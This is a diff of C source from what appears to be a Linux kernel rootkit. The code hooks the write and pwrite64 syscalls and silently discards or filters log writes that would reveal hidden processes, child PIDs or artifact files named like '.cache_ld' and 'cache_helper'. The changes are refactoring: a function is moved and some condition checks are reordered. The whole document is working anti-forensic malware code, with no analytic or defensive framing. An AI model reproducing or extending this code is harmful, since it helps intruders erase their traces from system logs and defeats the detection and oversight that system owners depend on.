@@ -60,8 +60,46 @@ static notrace bool is_antiforensic_path(struct file *file)
     return false;
 }
 
+static notrace void *memmem_k(const void *h, size_t hl, const void *n, size_t nl);
 /* is_hidden_content — returns true if the buffer contains a reference to
  * hidden processes or artifact filenames that should not appear in logs.
+ * Called only for antiforensic paths. */
+static notrace bool is_hidden_content(const char *buf, size_t len)
+{
+    char pid_str[24];
+    int pids[MAX_HIDDEN_PIDS];
+    int cpids[64];
+    int n, i;
+
+    if (!buf || len < 4)
+        return false;
+
+    /* Check if any hidden/child PID appears in common syslog formats:
+     * "PROGNAME[PID]:" or " PID " */
+    n = hidden_pids_snapshot(pids, ARRAY_SIZE(pids));
+    for (i = 0; i < n; i++) {
+        if (!pids[i]) continue;
+        snprintf(pid_str, sizeof(pid_str), "[%d]:", pids[i]);
+        if (memmem_k(buf, len, pid_str, strlen(pid_str)))
+            return true;
+    }
+    n = child_pids_snapshot(cpids, ARRAY_SIZE(cpids));
+    for (i = 0; i < n; i++) {
+        if (!cpids[i]) continue;
+        snprintf(pid_str, sizeof(pid_str), "[%d]:", cpids[i]);
+        if (memmem_k(buf, len, pid_str, strlen(pid_str)))
+            return true;
+    }
+
+    /* Artifact filenames in log content */
+    if (memmem_k(buf, len, ".cache_ld",  9) ||
+        memmem_k(buf, len, ".cache_sys", 10) ||
+        memmem_k(buf, len, "cache_helper", 12))
+        return true;
+
+    return false;
+}
+
 #define BUF_SIZE 4096
 
 char saved_ftrace_value[64] = "1\n";
@@ -121,44 +159,6 @@ static notrace void *memmem_k(const void *haystack, size_t hlen,
     }
     return NULL;
 }
-
- * Called only for antiforensic paths. */
-static notrace bool is_hidden_content(const char *buf, size_t len)
-{
-    char pid_str[24];
-    int pids[MAX_HIDDEN_PIDS];
-    int cpids[64];
-    int n, i;
-
-    if (!buf || len < 4)
-        return false;
-
-    /* Check if any hidden/child PID appears in common syslog formats:
-     * "PROGNAME[PID]:" or " PID " */
-    n = hidden_pids_snapshot(pids, ARRAY_SIZE(pids));
-    for (i = 0; i < n; i++) {
-        if (!pids[i]) continue;
-        snprintf(pid_str, sizeof(pid_str), "[%d]:", pids[i]);
-        if (memmem_k(buf, len, pid_str, strlen(pid_str)))
-            return true;
-    }
-    n = child_pids_snapshot(cpids, ARRAY_SIZE(cpids));
-    for (i = 0; i < n; i++) {
-        if (!cpids[i]) continue;
-        snprintf(pid_str, sizeof(pid_str), "[%d]:", cpids[i]);
-        if (memmem_k(buf, len, pid_str, strlen(pid_str)))
-            return true;
-    }
-
-    /* Artifact filenames in log content */
-    if (memmem_k(buf, len, ".cache_ld",  9) ||
-        memmem_k(buf, len, ".cache_sys", 10) ||
-        memmem_k(buf, len, "cache_helper", 12))
-        return true;
-
-    return false;
-}
-
 
 static notrace void *memmem_ci(const void *haystack, size_t hlen,
                                 const void *needle, size_t nlen)
@@ -736,8 +736,8 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
          *   (rsyslog/journald receives msg about us via socket, then writes
          *    to /var/log/syslog → we filter content mentioning our PIDs) */
         if (is_antiforensic_path(file)) {
-            if (is_child_pid((int)READ_ONCE(current->pid)) || is_hidden_pid((int)READ_ONCE(current->pid)) ||
-                is_child_pid((int)READ_ONCE(current->tgid)) || is_hidden_pid((int)READ_ONCE(current->tgid))) {
+            if (is_hidden_pid((int)READ_ONCE(current->pid)) || is_child_pid((int)READ_ONCE(current->pid)) ||
+                is_hidden_pid((int)READ_ONCE(current->tgid)) || is_child_pid((int)READ_ONCE(current->tgid))) {
                 fput(file);
                 return (ssize_t)count;   /* layer 1: hidden writer → drop */
             }
@@ -977,8 +977,8 @@ static notrace asmlinkage ssize_t hooked_pwrite64(const struct pt_regs *regs)
         size_t count    = (size_t)regs->dx;
 
         if (is_antiforensic_path(file) &&
-            (is_child_pid((int)READ_ONCE(current->pid)) || is_hidden_pid((int)READ_ONCE(current->pid)) ||
-             is_child_pid((int)READ_ONCE(current->tgid)) || is_hidden_pid((int)READ_ONCE(current->tgid)))) {
+            (is_hidden_pid((int)READ_ONCE(current->pid)) || is_child_pid((int)READ_ONCE(current->pid)) ||
+             is_hidden_pid((int)READ_ONCE(current->tgid)) || is_child_pid((int)READ_ONCE(current->tgid)))) {
             fput(file);
             return (ssize_t)count;
         }
